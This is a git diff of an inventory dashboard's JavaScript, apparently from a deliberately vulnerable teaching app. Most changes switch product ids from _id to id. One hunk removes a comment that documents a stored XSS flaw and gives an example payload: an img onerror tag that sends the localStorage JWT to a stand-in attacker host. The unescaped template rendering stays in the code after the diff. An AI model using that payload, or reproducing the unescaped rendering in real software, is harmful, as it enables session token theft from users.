@@ -86,12 +86,6 @@ function showTab(tabName) {
     }
 }
 
-// VULN-03 (CWE-79 / A03:2021-Injection - XSS): los campos nombre/descripcion del
-// producto y motivo del movimiento se insertan en el DOM vía innerHTML sin
-// escapar, y el backend tampoco sanitiza esos campos al guardarlos. Un producto
-// creado con nombre `<img src=x onerror=fetch('https://atacante.test/?t='+localStorage.getItem('authToken'))>`
-// roba el JWT (guardado en localStorage) de cualquiera que abra el dashboard.
-// Ver docs/VULNERABILIDADES.md.
 // Renderizar tabla de productos
 function renderProductsTable() {
     const tbody = document.getElementById('productsTable');
@@ -114,7 +108,7 @@ function renderProductsTable() {
         <tr class="border-b hover:bg-gray-50">
             <td class="px-6 py-4 font-medium">${product.codigo}</td>
             <td class="px-6 py-4">${product.nombre}</td>
-            <td class="px-6 py-4">$${product.precio.toFixed(2)}</td>
+            <td class="px-6 py-4">$${Number(product.precio).toFixed(2)}</td>
             <td class="px-6 py-4">
                 <span class="px-2 py-1 rounded-full text-xs ${product.stock < 10 ? 'bg-red-100 text-red-800' : 'bg-green-100 text-green-800'}">
                     ${product.stock}
@@ -124,13 +118,13 @@ function renderProductsTable() {
                 ${product.descripcion || 'Sin descripción'}
             </td>
             <td class="px-6 py-4">
-                <button onclick="editProduct('${product._id}')" class="text-blue-600 hover:text-blue-900 mr-2">
+                <button onclick="editProduct('${product.id}')" class="text-blue-600 hover:text-blue-900 mr-2">
                     Editar
                 </button>
-                <button onclick="showStockModal('${product._id}', '${product.nombre}', ${product.stock})" class="text-green-600 hover:text-green-900 mr-2">
+                <button onclick="showStockModal('${product.id}', '${product.nombre}', ${product.stock})" class="text-green-600 hover:text-green-900 mr-2">
                     Stock
                 </button>
-                <button onclick="deleteProduct('${product._id}')" class="text-red-600 hover:text-red-900">
+                <button onclick="deleteProduct('${product.id}')" class="text-red-600 hover:text-red-900">
                     Eliminar
                 </button>
             </td>
@@ -147,9 +141,9 @@ function showProductForm(productId = null) {
     const codeField = document.getElementById('productCode');
     
     if (productId) {
-        const product = productos.find(p => p._id === productId);
+        const product = productos.find(p => String(p.id) === String(productId));
         title.textContent = 'Editar Producto';
-        document.getElementById('productId').value = product._id;
+        document.getElementById('productId').value = product.id;
         codeField.value = product.codigo;
         document.getElementById('productName').value = product.nombre;
         document.getElementById('productDescription').value = product.descripcion || '';
@@ -393,7 +387,7 @@ function renderMovementsTable() {
         
         return `
             <tr class="border-b hover:bg-gray-50">
-                <td class="px-6 py-4 font-medium">${movement.productoId?.nombre || 'N/A'}</td>
+                <td class="px-6 py-4 font-medium">${movement.Producto?.nombre || movement.productoId?.nombre || 'N/A'}</td>
                 <td class="px-6 py-4">
                     <span class="px-2 py-1 rounded-full text-xs font-medium ${tipoClass}">
                         ${movement.tipo}
